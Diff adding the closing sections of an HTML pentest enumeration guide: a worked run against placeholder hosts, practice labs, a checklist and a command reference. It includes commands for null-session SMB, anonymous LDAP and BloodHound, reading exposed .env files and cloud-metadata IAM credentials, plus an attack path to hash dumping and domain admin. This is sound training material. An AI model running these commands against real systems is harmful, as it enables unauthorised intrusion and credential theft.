+7. Appendix (full scan output, wordlists, tool versions)</pre>
+<div class="note"><b>The note is the product.</b> A scan with no notes is a list of ports. A note with shares,
+users, versions, configs, and creds is an attack plan. Always export <code>-oA</code>, keep the CSVs, and
+tie every finding to a next step.</div>
+</section>
+
+<!-- ============ 27 ============ -->
+<section id="s27" data-n="27"><h2>Worked Example: One Full Enumeration Run</h2>
+<h3>Step 1 - Passive recon</h3>
+<pre>whois example.com
+dig -t SOA example.com ; dig -t NS example.com ; dig -t TXT example.com
+subfinder -d example.com -silent | httpx -silent -follow-redirects -status-code -title
+amass enum -passive -d example.com
+curl -s "https://crt.sh/?q=%.example.com&amp;output=json" | jq -r '.[].name_value' | sort -u
+waybackurls example.com | sort -u | grep -v "\.png\|\.jpg"
+shodan search "net:203.0.113.0/24"
+gitdorker -d example.com -o secrets.csv
+trufflehog git https://github.com/org/app.git</pre>
+<h3>Step 2 - Host discovery + port scan</h3>
+<pre>masscan -p1-65535 --rate=1000 203.0.113.0/24 -oG full.txt
+nmap -p- --open -T4 --min-rate 5000 203.0.113.5 -oN ports.txt
+nmap -sV -sC -p 22,80,443,445,139,161,389,3306,5432,6379,9200,1433,5985 203.0.113.5 -oA svc
+nmap -sU --top-ports 20 203.0.113.5 -oN udp.txt</pre>
+<h3>Step 3 - Per-service enumeration</h3>
+<pre># SMB (445)
+enum4linux-ng -A 203.0.113.5
+nxc smb 203.0.113.5 -u '' -p '' --shares --users --groups --policy --sessions
+smbmap -H 203.0.113.5
+smbclient -N //203.0.113.5/Public -c 'ls'
+rpcclient -U "" -N 203.0.113.5 -c 'enumdomusers'
+
+# LDAP (389)
+ldapsearch -x -H ldap://203.0.113.5 -b "" -s root
+ldapdomaindump -u corp/Administrator -p 'Pass' ldap://203.0.113.5
+bloodhound.py -c All -d corp.local -u Administrator -p 'Pass' --zip bh.zip
+
+# HTTP (80/443)
+ffuf -u http://203.0.113.5/FUZZ -w dirlist.txt -mc 200,301,302,403 -t 20
+ffuf -u http://203.0.113.5/FUZZ -w ext.txt -mc 200
+curl -s http://203.0.113.5/.git/HEAD
+curl -s http://203.0.113.5/.env
+curl -s http://203.0.113.5/actuator/env
+curl -s http://203.0.113.5/swagger.json
+ffuf -u http://203.0.113.5/api/FUZZ -w api.txt
+
+# SSH (22)
+nmap --script ssh-hostkey,ssh2-enum-algos,ssh-auth-methods,ssh-enum-algos -p 22 203.0.113.5
+ssh -vvv admin@203.0.113.5
+ssh-keygen -f id_rsa ; ssh -i id_rsa admin@203.0.113.5
+
+# SNMP (161)
+onesixtyone -c community.txt 203.0.113.5
+snmpwalk -v2c -c public 203.0.113.5
+
+# NFS (2049)
+showmount -e 203.0.113.5
+rpcinfo -p 203.0.113.5
+mount -t nfs 203.0.113.5:/share /mnt
+
+# DBs
+mysql -h 203.0.113.5 -u root -p
+psql -h 203.0.113.5 -U postgres -c "\l"
+sqlcmd -S 203.0.113.5 -U sa -P
+redis-cli -h 203.0.113.5 INFO ; redis-cli -h 203.0.113.5 CONFIG GET *
+curl http://203.0.113.5:9200/_cat/indices?v
+
+# Cloud metadata
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+TOKEN=$(curl -sX PUT http://169.254.169.254/latest/api/token -H "X-aws-ec2-metadata-token-ttl-seconds:21600")
+curl -s http://169.254.169.254/latest/meta-data/ -H "X-aws-ec2-metadata-token: $TOKEN"</pre>
+<h3>Step 4 - Correlate &amp; prioritise</h3>
+<pre># The findings that matter, ranked:
+1. .env / actuator exposed          -&gt; DB creds + API keys  (critical)
+2. SMB null session + writable share -&gt; drop webshell        (high)
+3. LDAP anonymous bind               -&gt; full AD object dump  (high)
+4. Default creds on Redis/Mongo      -&gt; full data access     (high)
+5. Kerberoastable SPN                -&gt; offline crack        (medium)
+6. Cloud metadata reachable          -&gt; IAM role creds       (medium)
+7. SMBv1 on, signing off             -&gt; NTLM relay           (medium)
+
+# Attack path:
+.env -&gt; DB creds -&gt; psql/redis -&gt; dump data -&gt; .ssh keys -&gt; ssh -&gt; shell
+BloodHound -&gt; GenericAll on DC -&gt; secretsdump -just-dc -&gt; all hashes -&gt; psexec -&gt; DA</pre>
+<h3>Step 5 - Notes</h3>
+<pre>CherryTree:
+  Host: 203.0.113.5  (web01)
+    SMB 445  - shares: Public (rw), Admins$ (ro), Users (rw)   null session
+    LDAP 389 - anonymous bind, corp.local, 40 users, 12 groups
+    HTTP 80  - /actuator/env exposed (DB creds, API keys)
+    SSH 22   - OpenSSH 8.2p1, publickey only
+    NFS 2049 - /share rw, root_squash
+    Redis 6379 - no auth, CONFIG GET works
+    Cloud - 169.254.169.254 reachable, IAM role "web01-role"
+  Next:
+    [ ] read .ssh keys from /home/admin/.ssh
+    [ ] dump redis keys (config get *)
+    [ ] bloodhound path to DC
+    [ ] check /actuator/heapdump for secrets
+    [ ] test SMB write on Public share</pre>
+<div class="note"><b>This is the whole point.</b> Enumeration that ends with "open ports" is a scan.
+Enumeration that ends with <i>creds, shares, configs, and a prioritised attack path</i> is enumeration.</div>
+</section>
+
+<!-- ============ 28 ============ -->
+<section id="s28" data-n="28"><h2>Practice Labs &amp; Practice Targets</h2>
+<div class="tw"><table>
+<tr><th>Lab / target</th><th>Focus</th><th>Notes</th></tr>
+<tr><td><b>TryHackMe</b> - "Complete Beginner" + "Skill Up: Network" + "Pentest" rooms</td><td>Passive recon, nmap, smb, enum, AD</td><td>Guided, great for fundamentals</td></tr>
+<tr><td><b>Hack The Box</b> - Starting Point + Active + Dante + Retrospective</td><td>Real enumeration, AD, bloodhound, relaying</td><td>Active = classic SMB/enum; Dante = internal topology</td></tr>
+<tr><td><b>PortSwigger Web Security Academy</b> - Access Control + Info Disclosure</td><td>HTTP enum, dirs, .git, JS, headers</td><td>Free, well structured</td></tr>
+<tr><td><b>PentesterLab</b> - SQLi, Auth, HTTP</td><td>HTTP/SQLi enumeration depth</td><td>Subscription</td></tr>
+<tr><td><b>OverTheWire / Natas</b></td><td>HTTP + auth + basic enum</td><td>Free, old but solid</td></tr>
+<tr><td><b>VulnHub / Metasploitable 2/3</b></td><td>Full enum, many services</td><td>Local, unlimited practice</td></tr>
+<tr><td><b>DVWA / bWAPP / Mutillidae</b></td><td>Web enum + SQLi</td><td>Classic web targets</td></tr>
+<tr><td><b>OWASP Juice Shop</b></td><td>Modern web app enum, JS, API</td><td>Free, docker</td></tr>
+<tr><td><b>SecLists + ffuf/feroxbuster</b></td><td>Dir/param/vhost busting drills</td><td>Wordlists are the skill</td></tr>
+<tr><td><b>Docker lab (vulhub)</b></td><td>Container/service vuln enumeration</td><td>Many CVE stacks</td></tr>
+</table></div>
+<h3>Drill routine (build the muscle)</h3>
+<ol>
+<li><b>Passive drill:</b> one domain &rarr; 20 subs &rarr; 5 historical URLs &r2192; 3 secrets. No tools, manual.</li>
+<li><b>Discovery drill:</b> <code>masscan</code> then <code>nmap -sV -sC</code> on found ports only.</li>
+<li><b>Service drill:</b> pick one service (SMB, LDAP, SNMP, NFS, HTTP) &rarr; enumerate with 3 different tools.</li>
+<li><b>Correlation drill:</b> take 5 findings &rarr; write the attack path + priority order.</li>
+<li><b>Notes drill:</b> write the note for every finding (asset, finding, impact, evidence, next step).</li>
+</ol>
+</section>
+
+<!-- ============ 29 ============ -->
+<section id="s29" data-n="29"><h2>Quick Checklist &amp; Final Reference</h2>
+<h3>Enumeration checklist</h3>
+<div class="cards">
+<div><b>1. Passive</b>WHOIS, DNS records, CT logs, subdomains, exposure DBs, repo secrets, breach DBs, metadata, dorks, Wayback</div>
+<div><b>2. Discovery</b>Live hosts (ping/ARP), full TCP + UDP, open ports, service/version, OS</div>
+<div><b>3. Fingerprint</b>Server/version headers, cookie names, SSH/SMB/LDAP banners, JARM, tech stack</div>
+<div><b>4. SMB</b>Shares, perms, users, groups, policies, null/guest, signing, SMB1 vs SMB2/3</div>
+<div><b>5. LDAP/AD</b>Users, groups, computers, OUs, SPNs, trusts, anonymous bind, BloodHound</div>
+<div><b>6. HTTP</b>Dirs, files, .git, .env, robots, sitemap, JS bundles, API endpoints, actuator, swagger, headers, methods</div>
+<div><b>7. DBs</b>Version, default creds, no-auth, schemas, dumps, users, grants</div>
+<div><b>8. No-auth services</b>Redis, Mongo, Memcached, ES, Kafka, RabbitMQ, Couch, Influx, Grafana</div>
+<div><b>9. Containers/Cloud</b>Docker API, K8s API, etcd, cloud metadata, S3 buckets, escape paths</div>
+<div><b>10. Creds</b>Null/guest, defaults, user enum, roasting, hash dump, key auth, secrets in files</div>
+<div><b>11. Topology</b>Traceroute, ARP, PTR, segmentation, cloud egress, WAF/IDS placement</div>
+<div><b>12. Correlate</b>Rank findings, write attack paths, record notes, export evidence</div>
+</div>
+<h3>Command quick reference</h3>
+<pre># Passive
+subfinder -d example.com -silent | httpx -silent -follow-redirects
+amass enum -passive -d example.com
+curl -s "https://crt.sh/?q=%.example.com&amp;output=json" | jq -r '.[].name_value' | sort -u
+waybackurls example.com | sort -u
+shodan search "net:203.0.113.0/24"
+trufflehog filesystem . ; gitleaks detect --source .
+
+# Discovery
+masscan -p1-65535 --rate=1000 203.0.113.0/24 -oG full.txt
+nmap -p- --open -T4 --min-rate 5000 host -oN ports.txt
+nmap -sV -sC -p- host -oA svc
+nmap -sU --top-ports 20 host
+rustscan -a host --range 1-65535 --ulimit 5000
+
+# Service enum
+enum4linux-ng -A host
+nxc smb host -u '' -p '' --shares --users --groups --policy --sessions --lsa
+smbmap -H host ; smbclient -L //host -N ; rpcclient -U "" -N host
+ldapsearch -x -H ldap://host -b "" -s root ; ldapdomaindump -u corp/u -p p ldap://host
+bloodhound.py -c All -d corp.local -u u -p p --zip bh.zip
+onesixtyone -c community.txt host ; snmpwalk -v2c -c public host
+showmount -e host ; rpcinfo -p host
+ffuf -u http://host/FUZZ -w dirlist.txt -mc 200,301,302,403 -t 20
+ffuf -u http://host/FUZZ -w ext.txt -mc 200
+curl -s http://host/.git/HEAD ; curl -s http://host/.env
+curl -s http://host/actuator/env ; curl -s http://host/swagger.json
+grep -rEo "(/api/[a-zA-Z0-9/_-]+)" *.js
+ssh-keygen ; ssh -i key user@host
+mysql -h host -u root ; psql -h host -U postgres ; redis-cli -h host
+curl http://host:9200/_cat/indices?v
+curl -s http://169.254.169.254/latest/meta-data/</pre>
+<h3>Final rules</h3>
+<ul>
+<li><b>Passive before active.</b> Free, quiet, and it finds things scans never do.</li>
+<li><b>Scan only what is open.</b> <code>masscan</code> for discovery, <code>nmap -sV -sC</code> for detail.</li>
+<li><b>Enumerate per service, not per host.</b> Each open port gets its own tool set.</li>
+<li><b>Check for no-auth first.</b> Redis/Mongo/ES/RabbitMQ with no auth is the easiest win there is.</li>
+<li><b>Check headers, cookies, JS, and sourcemaps.</b> Most missed findings live there.</li>
+<li><b>Correlate.</b> Version + config + credential = the finding. A scan is a map; enumeration is the terrain.</li>
+<li><b>Write it down.</b> Asset, finding, impact, evidence, next step - every time.</li>
+</ul>
+</section>
+
+<footer>Enumeration breakdown - single file, no external dependencies.
+Print via the button (print CSS included). Commands are illustrative; verify against your target and tool versions.</footer>
+</div>
+</div>
+
+<script>
+(function(){
+  const toc=document.getElementById('toc');
+  const ol=document.createElement('ol');
+  document.querySelectorAll('#main section').forEach(s=>{
+    const li=document.createElement('li');
+    const a=document.createElement('a');
+    a.href='#'+s.id;
+    a.textContent=(s.dataset.n||'')+'. '+s.querySelector('h2').textContent;
+    li.appendChild(a); ol.appendChild(li);
+  });
+  toc.appendChild(ol);
+})();
+function tog(){const b=document.body;
+  b.dataset.theme = b.dataset.theme==='dark' ? 'light':'dark';}
+function filter(q){
+  q=q.trim().toLowerCase();
+  document.querySelectorAll('#main section').forEach(s=>{
+    s.classList.toggle('hidden', q && !s.textContent.toLowerCase().includes(q));
+  });
+}
+function dl(){
+  const blob=new Blob(['<!DOCTYPE html>\n'+document.documentElement.outerHTML],
+    {type:'text/html;charset=utf-8'});
+  const a=document.createElement('a');
+  a.href=URL.createObjectURL(blob); a.download='enumeration-guide.html'; a.click();
+  URL.revokeObjectURL(a.href);
+}
+</script>
+</body>
+</html>
